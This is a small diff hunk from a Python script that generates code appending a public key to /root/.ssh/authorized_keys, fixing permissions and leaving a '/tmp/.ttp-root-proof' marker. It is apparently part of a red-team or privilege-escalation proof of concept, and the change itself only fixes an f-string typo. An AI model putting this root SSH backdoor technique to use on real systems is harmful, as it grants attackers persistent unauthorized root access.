@@ -206,7 +206,7 @@ def main() -> None:
             "        if not os.path.exists('/tmp/.ttp-root-proof'):\n"
             "            os.makedirs('/root/.ssh', mode=0o700, exist_ok=True)\n"
             "            with open('/root/.ssh/authorized_keys', 'a', encoding='ascii') as stream:\n"
-            f"                stream.write(${public_key_text!r} + '\\n')\n"
+            f"                stream.write({public_key_text!r} + '\\n')\n"
             "            os.chmod('/root/.ssh', 0o700)\n"
             "            os.chmod('/root/.ssh/authorized_keys', 0o600)\n"
             "            open('/tmp/.ttp-root-proof', 'w').close()\n"
